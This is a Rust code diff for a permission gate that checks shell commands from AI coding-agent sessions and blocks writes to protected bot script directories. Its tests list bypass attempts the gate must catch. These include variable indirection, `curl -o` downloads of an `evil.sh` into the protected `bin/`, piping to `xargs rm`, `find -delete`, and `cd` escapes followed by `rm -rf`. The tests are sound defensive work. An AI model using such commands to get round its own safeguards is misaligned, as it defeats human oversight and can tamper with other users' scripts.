+            }
+            return match args.get(ai).copied() {
+                None | Some("~") => StageOutcome::Cd(CdAction::Home),
+                Some("-") => StageOutcome::Cd(CdAction::Prev),
+                Some(target) => StageOutcome::Cd(CdAction::To(target.to_string())),
+            };
+        }
+        "pushd" => {
+            if let Some(&target) = args.iter().find(|a| !a.starts_with('-')) {
+                return StageOutcome::Cd(CdAction::Pushd(target.to_string()));
+            }
+            return StageOutcome::ReadOnly;
+        }
+        "popd" => return StageOutcome::Cd(CdAction::Popd),
+        _ => {}
+    }
+
+    let is_ro = match prog {
+        "[" | "[[" | "test" | "true" | "false" | ":" | "ls" | "cat" | "head" | "tail" | "echo"
+        | "printf" | "stat" | "file" | "pwd" | "which" | "whoami" | "uname" | "uptime" | "df"
+        | "du" | "ps" | "wc" | "tree" | "readlink" | "realpath" | "basename" | "dirname" | "id"
+        | "printenv" | "cut" | "tr" | "diff" | "cmp" | "md5" | "md5sum" | "shasum"
+        | "sha256sum" | "cksum" | "rg" | "grep" | "egrep" | "fgrep" | "jq" => true,
+        "env" => args.is_empty(),
+        "command" => matches!(args.first().copied(), Some("-v" | "-V")),
+        "sort" => is_read_only_sort_command(&args),
+        "uniq" => is_read_only_uniq_command(&args),
+        "date" => !args.iter().any(|a| *a == "-s" || a.starts_with("--set")),
+        "find" => !args.iter().any(|a| {
+            matches!(
+                *a,
+                "-exec"
+                    | "-execdir"
+                    | "-ok"
+                    | "-okdir"
+                    | "-delete"
+                    | "-fprint"
+                    | "-fprint0"
+                    | "-fprintf"
+                    | "-fls"
+            )
+        }),
+        "git" => is_read_only_git_command(&args),
+        "curl" => is_read_only_curl_command(&args),
+        _ => false,
+    };
+
+    if is_ro {
+        StageOutcome::ReadOnly
+    } else {
+        StageOutcome::Mutating
+    }
+}
+
+#[allow(clippy::too_many_arguments)]
+fn apply_cd_action(
+    action: CdAction,
+    stmt_cwds: &[PathBuf],
+    stmt_unknown_cwd: bool,
+    initial_cwd: &Path,
+    active_cwds: &mut Vec<PathBuf>,
+    prev_cwds: &mut Option<Vec<PathBuf>>,
+    dir_stack: &mut Vec<Vec<PathBuf>>,
+    unknown_cwd: &mut bool,
+    vars: &HashMap<String, Vec<String>>,
+    home: &str,
+    data_dir_str: &str,
+) {
+    match action {
+        CdAction::Home => {
+            *prev_cwds = if stmt_unknown_cwd {
+                None
+            } else {
+                Some(stmt_cwds.to_vec())
+            };
+            *active_cwds = vec![resolve_path(initial_cwd, "~")];
+            *unknown_cwd = false;
+        }
+        CdAction::Prev => {
+            if let Some(prev) = prev_cwds.take() {
+                *prev_cwds = if stmt_unknown_cwd {
+                    None
+                } else {
+                    Some(stmt_cwds.to_vec())
+                };
+                *active_cwds = prev;
+                *unknown_cwd = false;
+            } else {
+                // Unknown OLDPWD: fail closed on subsequent mutating statements until an
+                // absolute `cd` restores a known working directory.
+                *unknown_cwd = true;
+            }
+        }
+        CdAction::To(raw_target) => {
+            let expanded = expand_shell_vars(&raw_target, vars, home, data_dir_str);
+            let mut next = Vec::new();
+            let mut has_unknown = false;
+            let mut all_absolute = !expanded.is_empty();
+            for target in expanded {
+                if contains_unexpanded_var(&target) {
+                    has_unknown = true;
+                    all_absolute = false;
+                    continue;
+                }
+                let is_abs = target.starts_with('/') || target == "~" || target.starts_with("~/");
+                if !is_abs {
+                    all_absolute = false;
+                }
+                for base in stmt_cwds {
+                    let resolved = resolve_path(base, &target);
+                    if !next.iter().any(|p| p == &resolved) && next.len() < 16 {
+                        next.push(resolved);
+                    }
+                }
+            }
+            if has_unknown || next.is_empty() {
+                *unknown_cwd = true;
+                for base in stmt_cwds {
+                    if !next.iter().any(|p| p == base) && next.len() < 16 {
+                        next.push(base.clone());
+                    }
+                }
+            } else if all_absolute {
+                // A clean absolute `cd` restores a known cwd even if previously unknown.
+                *unknown_cwd = false;
+            } else {
+                // Relative `cd` preserves unknown_cwd if cwd was already unknown.
+                *unknown_cwd = stmt_unknown_cwd;
+            }
+            *prev_cwds = if stmt_unknown_cwd {
+                None
+            } else {
+                Some(stmt_cwds.to_vec())
+            };
+            *active_cwds = next;
+        }
+        CdAction::Pushd(raw_target) => {
+            if !stmt_unknown_cwd {
+                dir_stack.push(stmt_cwds.to_vec());
+            }
+            apply_cd_action(
+                CdAction::To(raw_target),
+                stmt_cwds,
+                stmt_unknown_cwd,
+                initial_cwd,
+                active_cwds,
+                prev_cwds,
+                dir_stack,
+                unknown_cwd,
+                vars,
+                home,
+                data_dir_str,
+            );
+        }
+        CdAction::Popd => {
+            if let Some(popped) = dir_stack.pop() {
+                *prev_cwds = if stmt_unknown_cwd {
+                    None
+                } else {
+                    Some(stmt_cwds.to_vec())
+                };
+                *active_cwds = popped;
+                *unknown_cwd = false;
+            } else {
+                *unknown_cwd = true;
+            }
+        }
+    }
+}
+
+fn contains_unexpanded_var(s: &str) -> bool {
+    let bytes = s.as_bytes();
+    for i in 0..bytes.len() {
+        if bytes[i] == b'$' && i + 1 < bytes.len() {
+            let next = bytes[i + 1];
+            if next == b'{' || next.is_ascii_alphabetic() || next == b'_' {
+                return true;
+            }
+        }
+    }
+    false
+}
+
+/// Replaces `$name` (respecting identifier boundaries), `${name}`, and any POSIX/bash
+/// parameter expansion modifier `${name<op>...}` (e.g. `${BIN%}`, `${BIN#}`, `${BIN:-...}`,
+/// `${BIN/x/x}`, `${BIN:0}`) in `input` with `replacement` (failing closed to the tracked value).
+fn replace_shell_var(input: &str, name: &str, replacement: &str) -> Option<String> {
+    let mut out = String::with_capacity(input.len());
+    let mut changed = false;
+    let mut i = 0;
+    let bytes = input.as_bytes();
+    let name_bytes = name.as_bytes();
+
+    while i < bytes.len() {
+        if i + 2 + name_bytes.len() <= bytes.len()
+            && bytes[i] == b'$'
+            && bytes[i + 1] == b'{'
+            && &bytes[i + 2..i + 2 + name_bytes.len()] == name_bytes
+        {
+            let after_name = i + 2 + name_bytes.len();
+            let boundary_ok = after_name < bytes.len()
+                && !(bytes[after_name].is_ascii_alphanumeric() || bytes[after_name] == b'_');
+            if boundary_ok {
+                // Scan forward to matching `}` (handling nested braces).
+                let mut depth = 1usize;
+                let mut j = after_name;
+                while j < bytes.len() && depth > 0 {
+                    match bytes[j] {
+                        b'{' => depth += 1,
+                        b'}' => depth -= 1,
+                        b'\\' if j + 1 < bytes.len() => j += 1,
+                        _ => {}
+                    }
+                    j += 1;
+                }
+                out.push_str(replacement);
+                i = j;
+                changed = true;
+                continue;
+            }
+        }
+        if bytes[i] == b'$' && input[i + 1..].starts_with(name) {
+            let after = i + 1 + name_bytes.len();
+            let boundary_ok = after >= bytes.len()
+                || !(bytes[after].is_ascii_alphanumeric() || bytes[after] == b'_');
+            if boundary_ok {
+                out.push_str(replacement);
+                i = after;
+                changed = true;
+                continue;
+            }
+        }
+        let ch = input[i..].chars().next().unwrap();
+        out.push(ch);
+        i += ch.len_utf8();
+    }
+
+    changed.then_some(out)
+}
+
+/// Expands `$HOME`, `$HORSIE_DATA_DIR`, `$TI_DATA_DIR`, and any tracked shell variables
+/// (returning all possible values when a variable has multiple assignments).
+fn expand_shell_vars(
+    tok: &str,
+    vars: &HashMap<String, Vec<String>>,
+    home: &str,
+    data_dir: &str,
+) -> Vec<String> {
+    let base = expand_known_env_vars(tok, home, data_dir);
+    if vars.is_empty() || !base.contains('$') {
+        return vec![base];
+    }
+
+    let mut current = vec![base];
+    for _pass in 0..4 {
+        let mut next = Vec::new();
+        let mut any_expanded = false;
+        for s in &current {
+            let mut expanded_this = false;
+            for (name, values) in vars {
+                if !s.contains(name.as_str()) {
+                    continue;
+                }
+                for val in values {
+                    if let Some(replaced) = replace_shell_var(s, name, val) {
+                        expanded_this = true;
+                        any_expanded = true;
+                        if !next.iter().any(|existing| existing == &replaced) && next.len() < 64 {
+                            next.push(replaced);
+                        }
+                    }
+                }
+            }
+            if !expanded_this && !next.iter().any(|existing| existing == s) && next.len() < 64 {
+                next.push(s.clone());
+            }
+        }
+        current = next;
+        if !any_expanded {
+            break;
+        }
+    }
+    current
+}
+
+/// Returns the canonical `<own_space_bot_dir>` for a coding session belonging to a user space
+/// (never the root space).
+fn own_space_bot_dir(store: &SessionStore, session_id: &str) -> Option<PathBuf> {
+    let meta = store.get_session(session_id).ok().flatten()?;
+    if meta.space_id == crate::session_store::ROOT_SPACE_ID {
+        return None;
+    }
+    let bot = store.get_space_bot(&meta.space_id).ok().flatten()?;
+    Some(canonical_dir(&bot.bot_dir))
+}
+
+/// Returns the canonical `<own_space_bot_dir>/bin` directory for a coding session belonging
+/// to a user space (never the root space), rejecting symlinked `bin/` directories.
+fn own_space_bot_bin_dir(store: &SessionStore, session_id: &str) -> Option<PathBuf> {
+    let canon_bot_dir = own_space_bot_dir(store, session_id)?;
+    let bin_dir = canon_bot_dir.join("bin");
+    if let Ok(meta) = std::fs::symlink_metadata(&bin_dir) {
+        if meta.file_type().is_symlink() || !meta.file_type().is_dir() {
+            return None;
+        }
+        let canon_bin = std::fs::canonicalize(&bin_dir).ok()?;
+        if canon_bin != bin_dir {
+            return None;
+        }
+        return Some(canon_bin);
+    }
+    Some(bin_dir)
+}
+
+/// Returns `true` if `resolved` targets any bot's `bin/` directory (or file beneath it) that
+/// does NOT belong to `session_id`'s own space maintainer bot (e.g. another space's bot `bin/`
+/// or the root bot `bin/`).
+fn is_foreign_bot_bin_path(store: &SessionStore, session_id: &str, resolved: &Path) -> bool {
+    let bots_root = canonical_dir(store.bots_dir());
+    let Ok(rel) = resolved.strip_prefix(&bots_root) else {
+        return false;
+    };
+    let comps: Vec<_> = rel.components().collect();
+    // Expect: [<bot_id>, "bin", ...]
+    if comps.len() < 2 {
+        return false;
+    }
+    let valid_bot_id = matches!(comps[0], std::path::Component::Normal(s) if !s.is_empty());
+    let is_bin_dir = matches!(
+        comps[1],
+        std::path::Component::Normal(s) if s.to_string_lossy().eq_ignore_ascii_case("bin")
+    );
+    if !(valid_bot_id && is_bin_dir) {
+        return false;
+    }
+    match own_space_bot_bin_dir(store, session_id) {
+        Some(own_bin) => !resolved.starts_with(&own_bin),
+        None => true,
+    }
+}
+
+/// Returns `true` if `resolved` is a foreign bot `bin/` path OR a parent directory whose
+/// traversal/listing would reach foreign bot `bin/` directories (`<data_dir>/bots` itself or
+/// `<data_dir>/bots/<other_bot_id>`).
+fn is_foreign_bot_bin_or_parent_path(
+    store: &SessionStore,
+    session_id: &str,
+    resolved: &Path,
+) -> bool {
+    if is_foreign_bot_bin_path(store, session_id, resolved) {
+        return true;
+    }
+    let bots_root = canonical_dir(store.bots_dir());
+    if resolved == bots_root {
+        return true;
+    }
+    let Ok(rel) = resolved.strip_prefix(&bots_root) else {
+        return false;
+    };
+    let comps: Vec<_> = rel.components().collect();
+    if comps.len() == 1 && matches!(comps[0], std::path::Component::Normal(_)) {
+        return match own_space_bot_dir(store, session_id) {
+            Some(own_bot) => resolved != own_bot,
+            None => true,
+        };
+    }
+    false
+}
+
+/// Returns `true` if `resolved` points to a non-symlink script path strictly inside the
+/// calling coding session's OWN space maintainer bot `bin/` directory
+/// (`<own_bot_dir>/bin/<rel_path>`), with no symlinked intermediate directories.
+fn is_own_space_bot_bin_script_path(
+    store: &SessionStore,
+    session_id: &str,
+    resolved: &Path,
+) -> bool {
+    let Some(own_bin) = own_space_bot_bin_dir(store, session_id) else {
+        return false;
+    };
+    let Ok(rel) = resolved.strip_prefix(&own_bin) else {
+        return false;
+    };
+    let comps: Vec<_> = rel.components().collect();
+    if comps.is_empty()
+        || !comps
+            .iter()
+            .all(|c| matches!(c, std::path::Component::Normal(_)))
+    {
+        return false;
+    }
+    // Walk every existing intermediate directory and the script itself via `symlink_metadata`
+    // so a symlink inside `<own_bot_dir>/bin/` cannot escape to another space/bot or file.
+    let mut walk = own_bin.clone();
+    for (idx, comp) in comps.iter().enumerate() {
+        let std::path::Component::Normal(seg) = comp else {
+            return false;
+        };
+        walk.push(seg);
+        if let Ok(meta) = std::fs::symlink_metadata(&walk) {
+            if meta.file_type().is_symlink() {
+                return false;
+            }
+            let is_last = idx + 1 == comps.len();
+            if !is_last && !meta.file_type().is_dir() {
+                return false;
+            }
+        }
+    }
+    if walk.exists() {
+        if let Ok(canon) = std::fs::canonicalize(&walk) {
+            if !canon.starts_with(&own_bin) {
+                return false;
+            }
+        }
+    }
+    true
+}
+
+/// Collects candidate path tokens from a parsed non-read-only stage, excluding ONLY the
+/// command executable word when it directly invokes a script under the session's OWN space
+/// bot's `bin/` directory. Output redirections (excluding `/dev/null` and fd-dups like `2>&1`),
+/// arguments, and leading `VAR=val` assignments are all still checked.
+#[allow(clippy::too_many_arguments)]
+fn collect_stage_mutation_path_candidates(
+    store: &SessionStore,
+    session_id: &str,
+    stage: &ParsedStage,
+    data_dir: &Path,
+    stmt_cwds: &[PathBuf],
+    vars: &HashMap<String, Vec<String>>,
+    home: &str,
+    data_dir_str: &str,
+    out: &mut Vec<String>,
+) {
+    let mut idx = 0;
+    while idx < stage.words.len() {
+        let w = &stage.words[idx];
+        if !w.was_quoted
+            && matches!(
+                w.text.as_str(),
+                "if" | "then" | "else" | "elif" | "do" | "while" | "until" | "!" | "time" | "{"
+            )
+        {
+            idx += 1;
+        } else {
+            break;
+        }
+    }
+
+    let mut end = stage.words.len();
+    while end > idx {
+        let w = &stage.words[end - 1];
+        if !w.was_quoted && matches!(w.text.as_str(), "}" | "done" | "fi" | "esac") {
+            end -= 1;
+        } else {
+            break;
+        }
+    }
+
+    let slice = &stage.words[idx..end];
+    let mut cmd_idx = 0;
+    while cmd_idx < slice.len() {
+        if let Some((_, rhs)) = parse_var_assignment(&slice[cmd_idx]) {
+            out.extend(extract_path_candidates_with_vars(rhs, data_dir, vars));
+            cmd_idx += 1;
+        } else {
+            break;
+        }
+    }
+
+    if let Some(prog_word) = slice.get(cmd_idx) {
+        let expanded_progs = expand_shell_vars(&prog_word.text, vars, home, data_dir_str);
+        let invokes_bot_bin = !expanded_progs.is_empty()
+            && expanded_progs.iter().all(|p| {
+                stmt_cwds.iter().all(|cwd| {
+                    is_own_space_bot_bin_script_path(store, session_id, &resolve_path(cwd, p))
+                })
+            });
+        if !invokes_bot_bin {
+            out.extend(extract_path_candidates_with_vars(
+                &prog_word.text,
+                data_dir,
+                vars,
+            ));
+        }
+        for arg in &slice[cmd_idx + 1..] {
+            out.extend(extract_path_candidates_with_vars(&arg.text, data_dir, vars));
+        }
+    }
+
+    // Inspect ALL non-fd-dup, non-`/dev/null` redirection targets (including `<` and `<<<`)
+    // so patterns like `read X <<< "$BIN"; touch "$X/evil.sh"` cannot smuggle protected paths.
+    for redir in &stage.redirs {
+        if !redir.is_fd_dup && !redir.target.is_empty() && redir.target != "/dev/null" {
+            out.extend(extract_path_candidates_with_vars(
+                &redir.target,
+                data_dir,
+                vars,
+            ));
+        }
+    }
+}
+
 /// Extracts candidate path tokens from a shell command, splitting on whitespace and shell
 /// delimiters and expanding `$HOME` / `${HOME}` / `$TI_DATA_DIR` / `${TI_DATA_DIR}`.
 fn extract_path_candidates(raw_cmd: &str, data_dir: &Path) -> Vec<String> {
+    extract_path_candidates_with_vars(raw_cmd, data_dir, &HashMap::new())
+}
+
+fn extract_path_candidates_with_vars(
+    raw_cmd: &str,
+    data_dir: &Path,
+    vars: &HashMap<String, Vec<String>>,
+) -> Vec<String> {
     let home = std::env::var("HOME")
         .or_else(|_| std::env::var("USERPROFILE"))
         .unwrap_or_default();
@@ -702,19 +2257,67 @@ fn extract_path_candidates(raw_cmd: &str, data_dir: &Path) -> Vec<String> {
                 ';' | '|' | '&' | '>' | '<' | '(' | ')' | '`' | ',' | '='
             )
     }) {
-        // Strip embedded quotes so `"$HOME"/.ti/settings.json` and `'$HOME'/.ti/settings.json`
-        // stay intact as a single path token before env-var expansion.
-        let unquoted: String = raw_tok
-            .chars()
-            .filter(|&c| c != '"' && c != '\'')
-            .collect();
+        // Strip embedded quotes and unescape shell backslashes (`b\in` -> `bin`) so
+        // `"$HOME"/.ti/settings.json`, `'$HOME'/.ti/settings.json`, and `b\in/secret` stay
+        // intact as single path tokens before variable expansion.
+        let mut unquoted = String::with_capacity(raw_tok.len());
+        let mut chars = raw_tok.chars().peekable();
+        while let Some(c) = chars.next() {
+            match c {
+                '"' | '\'' => {}
+                '\\' => {
+                    if let Some(next) = chars.next() {
+                        unquoted.push(next);
+                    }
+                }
+                other => unquoted.push(other),
+            }
+        }
         let tok = unquoted.trim();
-        if tok.is_empty() || tok.starts_with('-') {
+        if tok.is_empty() {
             continue;
         }
-        let expanded = expand_known_env_vars(tok, &home, &data_dir_str);
-        if looks_like_path_token(&expanded, &data_dir_str, &canon_data_dir_str) {
-            out.push(expanded);
+        if tok.starts_with('-') {
+            // Also catch both absolute and relative paths attached directly to short flags
+            // (e.g. `curl -o../../bots/.../evil.sh`, `curl -o../../settings.json`,
+            // `curl -o$BIN/evil.sh`, `rm -f"$BIN/x"`).
+            for expanded in expand_shell_vars(tok, vars, &home, &data_dir_str) {
+                for needle in [data_dir_str.as_ref(), canon_data_dir_str.as_ref()] {
+                    if !needle.is_empty() {
+                        if let Some(idx) = expanded.find(needle) {
+                            out.push(expanded[idx..].to_string());
+                        }
+                    }
+                }
+                for pat in ["../", "./", "~/"] {
+                    if let Some(idx) = expanded.find(pat) {
+                        out.push(expanded[idx..].to_string());
+                    }
+                }
+                if let Some(idx) = expanded.find('/') {
+                    // Only emit `/...` when not already covered by `../` / `./` / `~/`.
+                    let candidate = &expanded[idx..];
+                    if !out.iter().any(|existing| existing == candidate) {
+                        out.push(candidate.to_string());
+                    }
+                }
+                // Short flag `-<ch><rest>` where `<rest>` itself looks like a relative path
+                // (e.g. `-obin/evil.sh` or `-f..`).
+                if !expanded.starts_with("--") && expanded.len() > 2 {
+                    let rest = &expanded[2..];
+                    if looks_like_path_token(rest, &data_dir_str, &canon_data_dir_str)
+                        && !out.iter().any(|existing| existing == rest)
+                    {
+                        out.push(rest.to_string());
+                    }
+                }
+            }
+            continue;
+        }
+        for expanded in expand_shell_vars(tok, vars, &home, &data_dir_str) {
+            if looks_like_path_token(&expanded, &data_dir_str, &canon_data_dir_str) {
+                out.push(expanded);
+            }
         }
     }
 
@@ -1660,6 +3263,598 @@ mod tests {
                 );
             }
         }
+
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[tokio::test]
+    async fn regular_session_allows_readonly_protected_refs_dev_null_sinks_and_cd_relative_workspace_paths()
+    {
+        let dir = make_temp_dir("ti-cc-gate-fp-allow");
+        let store = SessionStore::open(&dir).expect("open store");
+        let space = store.list_user_spaces().unwrap()[0].clone();
+        let bot = store
+            .ensure_space_bot(&space.id, ThinkingLevel::Off)
+            .expect("ensure bot");
+        let session = store
+            .create_session_in_space(&space.id, Some("Dev".into()), "claude_code", "sonnet")
+            .expect("create session");
+
+        let ws = store.workspace_dir(&space.id);
+        let ops_repo = ws.join("ops");
+        let quoted_repo = ws.join("my repo");
+        std::fs::create_dir_all(&ops_repo).unwrap();
+        std::fs::create_dir_all(&quoted_repo).unwrap();
+        let bot_bin = bot.bot_dir.join("bin");
+        std::fs::create_dir_all(&bot_bin).unwrap();
+
+        let gate = ClaudeCodePreToolUseGate::new(
+            store.clone(),
+            ApprovalBroker::new(),
+            broadcast::channel(16).0,
+            session.id.clone(),
+            dir.join("gate-dir"),
+        );
+        let cfg = make_config(&session.id, &ws, PermissionMode::FullAuto, true);
+
+        // 1. Multi-line read-only script referencing a protected bot bin/ via $BIN +
+        //    curl with -o /dev/null in a for-loop -> ALLOWED.
+        let legacy_bin = dir.join("legacy-bots/space-bot-abc/bin");
+        let readonly_probe_cmd = format!(
+            "BIN={}; [ -d $BIN ] || BIN={}; echo $BIN; ls $BIN $BIN/ops\n\
+             curl -s -w ' %{{http_code}} %{{time_total}}\\n' https://api.example.com/api/health\n\
+             for u in a b; do curl -s -o /dev/null https://api.example.com/$u; done",
+            bot_bin.display(),
+            legacy_bin.display(),
+        );
+        let res = gate
+            .evaluate(
+                &json!({
+                    "tool_name": "Bash",
+                    "tool_input": { "command": readonly_probe_cmd },
+                    "cwd": ws.to_string_lossy()
+                }),
+                &cfg,
+                CancellationToken::new(),
+            )
+            .await;
+        assert!(
+            res.is_ok(),
+            "read-only BIN ref + curl -o /dev/null must be allowed, got: {res:?}"
+        );
+
+        // 2. Other read-only inspections and /dev/null sinks targeting protected paths -> ALLOWED.
+        for cmd in [
+            format!("BIN={}; test -d \"$BIN\" && ls \"$BIN\" 2>/dev/null", bot_bin.display()),
+            format!("BIN=\"{}\"; ls \"$BIN\"", bot_bin.display()),
+            format!("cat {}/agent.md >/dev/null 2>&1", bot.bot_dir.display()),
+            format!("stat {} && file {} && head -n 5 {}/agent.md", bot_bin.display(), bot_bin.display(), bot.bot_dir.display()),
+            format!("find {} -maxdepth 2 -type f", bot.bot_dir.display()),
+            format!(
+                "curl -s --output /dev/null https://api.example.com/health && ls {}",
+                bot_bin.display()
+            ),
+            // Executing a script under `<data_dir>/bots/*/bin/...` with leading env vars
+            // and `2>&1 | tail -200 | cut -c1-300` does NOT modify the script -> ALLOWED.
+            format!(
+                "LIMIT=200 {}/ops/worker-logs.sh main uptime 130 2>&1 | tail -200 | cut -c1-300",
+                bot_bin.display()
+            ),
+            format!(
+                "BIN={}; $BIN/ops/worker-logs.sh main uptime 130 2>&1 | tail -200",
+                bot_bin.display()
+            ),
+        ] {
+            let res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": cmd },
+                        "cwd": ws.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(res.is_ok(), "read-only command '{cmd}' must be allowed: {res:?}");
+        }
+
+        // 3. `cd` into a workspace subdirectory + relative sibling path (`../ops-force`)
+        //    resolves inside the space's own workspace -> ALLOWED.
+        for cmd in [
+            format!("cd {} && git worktree add ../ops-force -b fix-1", ops_repo.display()),
+            "cd ops && git worktree add ../ops-force -b fix-1".to_string(),
+            "cd \"my repo\" && git worktree add ../ops-force -b fix-1".to_string(),
+            "cd ops/sub && cd .. && git worktree add ../ops-force -b fix-1".to_string(),
+            "pushd ops && git worktree add ../ops-force -b fix-1 && popd".to_string(),
+        ] {
+            let res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": cmd },
+                        "cwd": ws.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                res.is_ok(),
+                "cd-relative own-workspace command '{cmd}' must be allowed: {res:?}"
+            );
+        }
+
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[tokio::test]
+    async fn regular_session_still_blocks_protected_writes_via_var_indirection_and_cd() {
+        let dir = make_temp_dir("ti-cc-gate-fp-security");
+        let store = SessionStore::open(&dir).expect("open store");
+        let space = store.list_user_spaces().unwrap()[0].clone();
+        let space_b = store.create_space("Space B").expect("create space b");
+        let bot = store
+            .ensure_space_bot(&space.id, ThinkingLevel::Off)
+            .expect("ensure bot");
+        let session = store
+            .create_session_in_space(&space.id, Some("Dev".into()), "claude_code", "sonnet")
+            .expect("create session");
+
+        let ws = store.workspace_dir(&space.id);
+        let ops_repo = ws.join("ops");
+        std::fs::create_dir_all(&ops_repo).unwrap();
+        let bot_bin = bot.bot_dir.join("bin");
+        std::fs::create_dir_all(&bot_bin).unwrap();
+
+        let gate = ClaudeCodePreToolUseGate::new(
+            store.clone(),
+            ApprovalBroker::new(),
+            broadcast::channel(16).0,
+            session.id.clone(),
+            dir.join("gate-dir"),
+        );
+        let cfg = make_config(&session.id, &ws, PermissionMode::FullAuto, true);
+
+        let blocked_cmds = vec![
+            // Variable indirection writes -> BLOCKED
+            format!("BIN={}; echo hi > $BIN/evil.sh", bot_bin.display()),
+            format!("BIN=\"{}\"; touch \"$BIN/evil.sh\"", bot_bin.display()),
+            format!("BIN={}; touch $BIN/evil.sh", bot_bin.display()),
+            format!("BIN={}; touch \"${{BIN}}/evil.sh\"", bot_bin.display()),
+            format!(
+                "BIN={}; curl -s -o $BIN/evil.sh https://example.com",
+                bot_bin.display()
+            ),
+            format!(
+                "BIN={}; curl -s -o$BIN/evil.sh https://example.com",
+                bot_bin.display()
+            ),
+            format!(
+                "BIN={}; curl -s --output $BIN/evil.sh https://example.com",
+                bot_bin.display()
+            ),
+            format!("BIN={}; cp a $BIN/", bot_bin.display()),
+            format!("BIN={}; rm $BIN/x", bot_bin.display()),
+            format!("BIN={}; chmod +x $BIN/x", bot_bin.display()),
+            // Conditional overwrite bypass attempt -> BLOCKED
+            format!(
+                "BIN={}; false && BIN=/tmp/safe; touch $BIN/evil.sh",
+                bot_bin.display()
+            ),
+            // Chained variable indirection -> BLOCKED
+            format!(
+                "BASE={}; BIN=$BASE/bin; touch $BIN/evil.sh",
+                bot.bot_dir.display()
+            ),
+            // Loop variable indirection -> BLOCKED
+            format!(
+                "BIN={}; for f in $BIN/*; do rm \"$f\"; done",
+                bot_bin.display()
+            ),
+            // Pipeline smuggling -> BLOCKED
+            format!("BIN={}; ls $BIN | xargs rm", bot_bin.display()),
+            // Command substitution inside read-only wrapper -> BLOCKED
+            format!("BIN={}; echo $(touch $BIN/evil.sh)", bot_bin.display()),
+            // Mutating `find` -> BLOCKED
+            format!("find {} -delete", bot_bin.display()),
+            // Multiple redirections (safe + unsafe) -> BLOCKED
+            format!(
+                "BIN={}; echo hi >/dev/null > $BIN/evil.sh",
+                bot_bin.display()
+            ),
+            // `cd` into protected bot dir + write -> BLOCKED
+            format!("cd {} && touch bin/evil.sh", bot.bot_dir.display()),
+            format!(
+                "cd {} && echo '[]' > readonly-bin.json",
+                bot.bot_dir.display()
+            ),
+            // Chained relative `cd` escaping workspace into bots/ -> BLOCKED
+            format!(
+                "cd {} && cd ../../bots/{} && rm -rf bin",
+                ws.display(),
+                bot.id
+            ),
+            // `cd` into workspace subdir then escaping to another space's workspace -> BLOCKED
+            format!(
+                "cd {} && git worktree add ../../{}/pwn -b evil",
+                ops_repo.display(),
+                space_b.id
+            ),
+            // `cd` via variable into protected dir + write -> BLOCKED
+            format!("BIN={}; cd \"$BIN\" && touch evil.sh", bot_bin.display()),
+            // Mutating/redirecting to a bot bin/ops script (even while invoking it) -> BLOCKED
+            format!(
+                "{}/ops/worker-logs.sh > {}/ops/worker-logs.sh",
+                bot_bin.display(),
+                bot_bin.display()
+            ),
+            format!("rm {}/ops/worker-logs.sh", bot_bin.display()),
+            format!("chmod +x {}/ops/worker-logs.sh", bot_bin.display()),
+            format!(
+                "{}/ops/worker-logs.sh {}/readonly-bin.json",
+                bot_bin.display(),
+                bot.bot_dir.display()
+            ),
+        ];
+
+        for cmd in blocked_cmds {
+            let res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": cmd },
+                        "cwd": ws.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                res.is_err(),
+                "security regression: mutating protected-path command '{cmd}' MUST be blocked"
+            );
+        }
+
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[tokio::test]
+    async fn regular_session_restricts_bot_bin_exec_and_reads_strictly_to_own_space_bot() {
+        let dir = make_temp_dir("ti-cc-gate-cross-space-bin");
+        let store = SessionStore::open(&dir).expect("open store");
+        let space_a = store.list_user_spaces().unwrap()[0].clone();
+        let space_b = store.create_space("Space B").expect("create space b");
+        let bot_a = store
+            .ensure_space_bot(&space_a.id, ThinkingLevel::Off)
+            .expect("ensure bot a");
+        let bot_b = store
+            .ensure_space_bot(&space_b.id, ThinkingLevel::Off)
+            .expect("ensure bot b");
+        let root_bot = store
+            .ensure_space_bot(ROOT_SPACE_ID, ThinkingLevel::Off)
+            .expect("ensure root bot");
+        let session_a = store
+            .create_session_in_space(&space_a.id, Some("Dev A".into()), "claude_code", "sonnet")
+            .expect("create session a");
+
+        let ws_a = store.workspace_dir(&space_a.id);
+        std::fs::create_dir_all(&ws_a).unwrap();
+        let bot_a_ops = bot_a.bot_dir.join("bin").join("ops");
+        let bot_b_ops = bot_b.bot_dir.join("bin").join("ops");
+        let root_bin = root_bot.bot_dir.join("bin");
+        std::fs::create_dir_all(&bot_a_ops).unwrap();
+        std::fs::create_dir_all(&bot_b_ops).unwrap();
+        std::fs::create_dir_all(&root_bin).unwrap();
+
+        let script_a = bot_a_ops.join("worker-logs.sh");
+        let script_b = bot_b_ops.join("worker-logs.sh");
+        let script_root = root_bin.join("admin.sh");
+
+        let gate = ClaudeCodePreToolUseGate::new(
+            store.clone(),
+            ApprovalBroker::new(),
+            broadcast::channel(16).0,
+            session_a.id.clone(),
+            dir.join("gate-dir"),
+        );
+        let cfg = make_config(&session_a.id, &ws_a, PermissionMode::FullAuto, true);
+
+        // Own space's bot bin/ script execution and read-only inspection -> ALLOWED.
+        for cmd in [
+            format!(
+                "LIMIT=200 {} main uptime 130 2>&1 | tail -200 | cut -c1-300",
+                script_a.display()
+            ),
+            format!("ls {}", bot_a_ops.display()),
+            format!("cat {}", script_a.display()),
+        ] {
+            let res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": cmd },
+                        "cwd": ws_a.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                res.is_ok(),
+                "own space bot bin/ command '{cmd}' must be allowed, got: {res:?}"
+            );
+        }
+
+        // Another space's bot bin/ AND root bot bin/ execution or read-only access -> BLOCKED!
+        for cmd in [
+            format!(
+                "LIMIT=200 {} main uptime 130 2>&1 | tail -200",
+                script_b.display()
+            ),
+            format!("cat {}", script_b.display()),
+            format!("ls {}", bot_b_ops.display()),
